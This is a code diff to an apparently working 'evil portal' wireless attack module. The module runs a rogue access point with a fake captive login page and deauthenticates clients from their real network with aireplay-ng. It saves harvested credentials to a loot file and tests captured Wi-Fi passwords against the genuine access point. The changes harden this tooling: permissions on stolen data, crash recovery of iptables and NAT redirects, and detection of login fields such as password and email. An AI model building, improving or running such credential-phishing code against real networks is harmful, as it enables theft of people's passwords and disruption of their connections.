@@ -37,9 +37,11 @@ import hmac
 import html
 import ipaddress
 import json
+import os
 import re
 import secrets
 import subprocess
+import tempfile
 import threading
 import time
 from dataclasses import dataclass
@@ -143,7 +145,53 @@ class PortalTemplate:
 
 
 def loot_root(paths) -> Path:
-    return Path(paths.data) / "loot" / "evilportal"
+    root = Path(paths.data) / "loot" / "evilportal"
+    try:
+        root.mkdir(parents=True, exist_ok=True, mode=0o700)
+        os.chmod(root, 0o700)
+    except OSError:
+        pass
+    return root
+
+
+def _state_path(paths) -> Path:
+    return Path(paths.data) / "evilportal" / "state.json"
+
+
+def _save_state(paths, state: dict) -> None:
+    target = _state_path(paths)
+    tmp = None
+    try:
+        target.parent.mkdir(parents=True, exist_ok=True, mode=0o700)
+        try:
+            os.chmod(target.parent, 0o700)
+        except OSError:
+            pass
+        fd, tmp = tempfile.mkstemp(prefix=".state-", suffix=".tmp",
+                                   dir=str(target.parent))
+        with os.fdopen(fd, "w", encoding="utf-8") as handle:
+            handle.write(json.dumps(state, indent=2) + "\n")
+        try:
+            os.chmod(tmp, 0o600)
+        except OSError:
+            pass
+        os.replace(tmp, target)
+        tmp = None
+    except OSError:
+        pass
+    finally:
+        if tmp is not None:
+            try:
+                os.unlink(tmp)
+            except OSError:
+                pass
+
+
+def _clear_state(paths) -> None:
+    try:
+        _state_path(paths).unlink(missing_ok=True)
+    except OSError:
+        pass
 
 
 def runs_root(paths) -> Path:
@@ -351,11 +399,25 @@ def load_options(paths) -> PortalOptions:
 
 def save_options(paths, options: PortalOptions) -> Path:
     target = options_path(paths)
-    target.parent.mkdir(parents=True, exist_ok=True)
-    tmp = target.with_suffix(".tmp")
-    tmp.write_text(json.dumps(dataclasses.asdict(options), indent=2) + "\n",
-                   encoding="utf-8")
-    tmp.replace(target)
+    target.parent.mkdir(parents=True, exist_ok=True, mode=0o700)
+    fd, name = tempfile.mkstemp(prefix=".evilportal-", suffix=".tmp",
+                                dir=str(target.parent))
+    tmp = Path(name)
+    try:
+        with os.fdopen(fd, "w", encoding="utf-8") as handle:
+            handle.write(json.dumps(dataclasses.asdict(options), indent=2)
+                         + "\n")
+        try:
+            os.chmod(tmp, 0o600)
+        except OSError:
+            pass
+        os.replace(tmp, target)
+    except Exception:
+        try:
+            tmp.unlink(missing_ok=True)
+        except OSError:
+            pass
+        raise
     return target
 
 
@@ -491,6 +553,8 @@ class CredentialStore:
             "fields": shown,
             "valid": valid,
         }
+        if not shown:
+            return record
         with self._lock:
             self._records.append(record)
             self._total += 1
@@ -501,6 +565,10 @@ class CredentialStore:
 
     def _append(self, record: dict) -> None:
         self.path.parent.mkdir(parents=True, exist_ok=True, mode=0o700)
+        try:
+            os.chmod(self.path.parent, 0o700)
+        except OSError:
+            pass
         fresh = not self.path.exists() or self.path.stat().st_size == 0
         fields_text = ", ".join(f"{key}: {value}" for key, value in record["fields"])
         valid = "" if record["valid"] is None else str(record["valid"]).lower()
@@ -509,6 +577,10 @@ class CredentialStore:
             if fresh:
                 writer.writerow(CSV_HEADER)
             writer.writerow([record["timestamp"], record["ssid"], fields_text, valid])
+        try:
+            os.chmod(self.path, 0o600)
+        except OSError:
+            pass
 
     def total(self) -> int:
         with self._lock:
@@ -601,9 +673,17 @@ def credential_count(paths) -> int:
 def _journal(path: Path, line: str) -> None:
     try:
         path.parent.mkdir(parents=True, exist_ok=True, mode=0o700)
+        try:
+            os.chmod(path.parent, 0o700)
+        except OSError:
+            pass
         with path.open("a", encoding="utf-8") as fh:
             text = line.replace("\r", " ").replace("\n", " ")[:400]
             fh.write(time.strftime("%Y-%m-%dT%H:%M:%S ") + text + "\n")
+        try:
+            os.chmod(path, 0o600)
+        except OSError:
+            pass
     except OSError:
         pass
 
@@ -804,9 +884,9 @@ class PortalRequestHandler(BaseHTTPRequestHandler):
                 "</head><body></body></html>" % self.server.options.gateway,
             )
 
-        # A captured form can arrive on any path; Bruce treats any request
-        # with arguments as a credential submission.
-        if pairs:
+        # A captured login form can arrive on any path, but ordinary query
+        # strings (captive-probe cache busters, assets) are not submissions.
+        if pairs and self._looks_like_form(pairs):
             return self._capture(pairs)
         if path in ("/", "/index.html", "/post"):
             return self._serve_portal()
@@ -814,6 +894,17 @@ class PortalRequestHandler(BaseHTTPRequestHandler):
         if any(hint in lowered for hint in _CAPTIVE_HINTS):
             return self._redirect("http://%s/" % self.server.options.gateway)
         return self._serve_portal()
+
+    def _looks_like_form(self, pairs: list[tuple[str, str]]) -> bool:
+        if self.command == "POST":
+            return True
+        content_type = (self.headers.get("Content-Type") or "").lower()
+        if "form" in content_type:
+            return True
+        keys = {str(key or "").strip().lower() for key, _value in pairs}
+        credential = {"password", "pass", "passwd", "pwd", "email", "user",
+                      "username", "login", "account"}
+        return bool(keys & credential)
 
     # -- portal pages ---------------------------------------------------
     def _serve_portal(self) -> None:
@@ -933,6 +1024,9 @@ def spare_sta_iface(ap_iface: str = "", data_root=None) -> str:
     return candidates[0]["name"] if candidates else ""
 
 
+_VERIFY_LOCK = threading.Lock()
+
+
 def verify_credentials(ssid: str, password: str, iface: str,
                        bssid: str = "", timeout: int = 20, job=None) -> bool:
     """Try the captured password against the real AP on a spare STA iface."""
@@ -954,13 +1048,15 @@ def verify_credentials(ssid: str, password: str, iface: str,
     if job is not None:
         job.log(f"# verifying {ssid!r} on {iface} (password hidden)")
     try:
-        rc, out, err = run_cmd(argv, timeout=timeout + 8)
+        with _VERIFY_LOCK:
+            try:
+                rc, out, err = run_cmd(argv, timeout=timeout + 8)
+            finally:
+                run_cmd(["nmcli", "device", "disconnect", iface], timeout=10)
     except Exception as exc:
         if job is not None:
             job.log(f"!verify failed: {exc}")
         return False
-    finally:
-        run_cmd(["nmcli", "device", "disconnect", iface], timeout=10)
     if rc != 0 and job is not None:
         text = ((out or "") + " " + (err or "")).strip().replace("\n", " ")
         job.log(f"!verify: {text[:120] or f'exit {rc}'}")
@@ -1056,7 +1152,7 @@ class DeauthRunner:
             _stop_process(self._proc, "aireplay-ng", self.job)
             self._proc = None
         if self._thread is not None:
-            self._thread.join(timeout=3)
+            self._thread.join(timeout=5)
             self._thread = None
         self._stop_monitor()
 
@@ -1117,7 +1213,7 @@ def _stop_process(proc, name: str, job) -> None:
     job.log(f"+ stopped {name}")
 
 
-def _restore_iface(iface: str, job) -> None:
+def _restore_iface(iface: str, job=None) -> None:
     if not iface:
         return
     run_cmd(["ip", "link", "set", iface, "down"], timeout=6)
@@ -1125,7 +1221,61 @@ def _restore_iface(iface: str, job) -> None:
     run_cmd(["ip", "link", "set", iface, "up"], timeout=6)
     if tool("nmcli") is not None:
         run_cmd(["nmcli", "device", "set", iface, "managed", "yes"], timeout=8)
-    job.log(f"+ restored {iface} to managed mode")
+    if job is not None:
+        job.log(f"+ restored {iface} to managed mode")
+
+
+def recover(paths, log=None) -> bool:
+    """Clean up network state left behind by a crashed portal run."""
+    path = _state_path(paths)
+    try:
+        raw = json.loads(path.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        _clear_state(paths)
+        return False
+    if not isinstance(raw, dict):
+        _clear_state(paths)
+        return True
+    iface = str(raw.get("iface") or "")
+    gateway = str(raw.get("gateway") or "")
+    if raw.get("redirect") and iface and raw.get("port"):
+        try:
+            port = int(raw.get("port"))
+        except (TypeError, ValueError):
+            port = 0
+        if port:
+            run_cmd(["iptables", "-t", "nat", "-D", "PREROUTING",
+                     "-i", iface, "-p", "tcp", "--dport", "80",
+                     "-j", "REDIRECT", "--to-ports", str(port)], timeout=8)
+            if log is not None:
+                log("removed stale portal iptables redirect")
+    nat = raw.get("nat")
+    if isinstance(nat, dict):
+        rules = nat.get("rules")
+        state = apnet.NatState(
+            enabled=bool(nat.get("enabled", True)),
+            upstream=str(nat.get("upstream") or ""),
+            ap_iface=str(nat.get("ap_iface") or ""),
+            previous_forward=str(nat.get("previous_forward") or ""),
+            rules=[list(row) for row in rules] if isinstance(rules, list)
+            and all(isinstance(row, list) for row in rules) else [],
+        )
+        if state.enabled:
+            apnet.disable_nat(state, None)
+            if log is not None:
+                log("removed stale portal NAT rules")
+    if iface:
+        try:
+            ipaddress.IPv4Address(gateway)
+            run_cmd(["ip", "addr", "del", f"{gateway}/24", "dev", iface],
+                    timeout=6)
+        except ValueError:
+            pass
+        _restore_iface(iface)
+        if log is not None:
+            log(f"restored {iface}")
+    _clear_state(paths)
+    return True
 
 
 def _write_hostapd(path: Path, iface: str, ssid: str, channel: int,
@@ -1247,7 +1397,18 @@ def _start_portal_server(address, template_text, store, options, token, journal,
             redirect = True
         thread = threading.Thread(target=server.serve_forever,
                                   name="cinder-evilportal-http", daemon=True)
-        thread.start()
+        try:
+            thread.start()
+        except Exception as exc:
+            try:
+                server.server_close()
+            except Exception:
+                pass
+            if redirect:
+                run_cmd(["iptables", "-t", "nat", "-D", "PREROUTING",
+                         "-i", iface, "-p", "tcp", "--dport", "80",
+                         "-j", "REDIRECT", "--to-ports", str(port)], timeout=8)
+            return None, 0, False, str(exc)
         return server, port, redirect, ""
     return None, 0, False, last_error
 
@@ -1289,6 +1450,7 @@ def run(paths, options: PortalOptions, job) -> bool:
         job.log(f"!radio busy with {held.holder}")
         return False
     try:
+        recover(paths, job.log)
         return _run_locked(paths, options, template, text, job)
     finally:
         radio.release("evilportal")
@@ -1310,9 +1472,14 @@ def _run_locked(paths, options: PortalOptions, template: PortalTemplate,
     ap_name = clean_ssid(options.ap_name)
     options.ap_name = ap_name
 
+    loot_root(paths)
     root = runs_root(paths) / (
         dt.datetime.now().strftime("%Y%m%d-%H%M%S-") + secrets.token_hex(3))
     root.mkdir(parents=True, exist_ok=True, mode=0o700)
+    try:
+        os.chmod(root, 0o700)
+    except OSError:
+        pass
     hostapd_conf = root / "cinder-evilportal-hostapd.conf"
     dnsmasq_conf = root / "cinder-evilportal-dnsmasq.conf"
     journal_path = root / "portal.log"
@@ -1361,6 +1528,24 @@ def _run_locked(paths, options: PortalOptions, template: PortalTemplate,
     port = 0
     deauth = None
     nat_state = apnet.NatState()
+
+    def persist_state() -> None:
+        nat_data = None
+        if nat_state.enabled:
+            nat_data = {
+                "enabled": True,
+                "upstream": nat_state.upstream,
+                "ap_iface": nat_state.ap_iface,
+                "previous_forward": nat_state.previous_forward,
+                "rules": nat_state.rules,
+            }
+        _save_state(paths, {
+            "iface": iface, "gateway": gateway,
+            "redirect": bool(redirect), "port": int(port or 0),
+            "nat": nat_data, "started": time.time(),
+        })
+
+    persist_state()
     try:
         if tool("nmcli") is not None:
             run_cmd(["nmcli", "device", "set", iface, "managed", "no"], timeout=8)
@@ -1384,6 +1569,7 @@ def _run_locked(paths, options: PortalOptions, template: PortalTemplate,
             upstream = options.upstream or radio.default_iface()
             if upstream and upstream != iface:
                 nat_state = apnet.enable_nat(upstream, iface, job)
+                persist_state()
             else:
                 job.log("!NAT skipped: no separate upstream interface")
 
@@ -1392,6 +1578,7 @@ def _run_locked(paths, options: PortalOptions, template: PortalTemplate,
         if server is None:
             job.log("!portal HTTP server failed: " + (error or "unknown error"))
             return False
+        persist_state()
         job.log(f"+ portal http://{gateway}/  (ssid {ap_name!r}, port {port})")
 
         if options.deauth:
@@ -1460,5 +1647,6 @@ def _run_locked(paths, options: PortalOptions, template: PortalTemplate,
         _stop_process(hostapd_proc, "hostapd", job)
         run_cmd(["ip", "addr", "del", f"{gateway}/24", "dev", iface], timeout=6)
         _restore_iface(iface, job)
+        _clear_state(paths)
         job.log(f"+ creds {creds_path}")
         job.log(f"+ {store.total()} credential(s) captured; log {journal_path}")
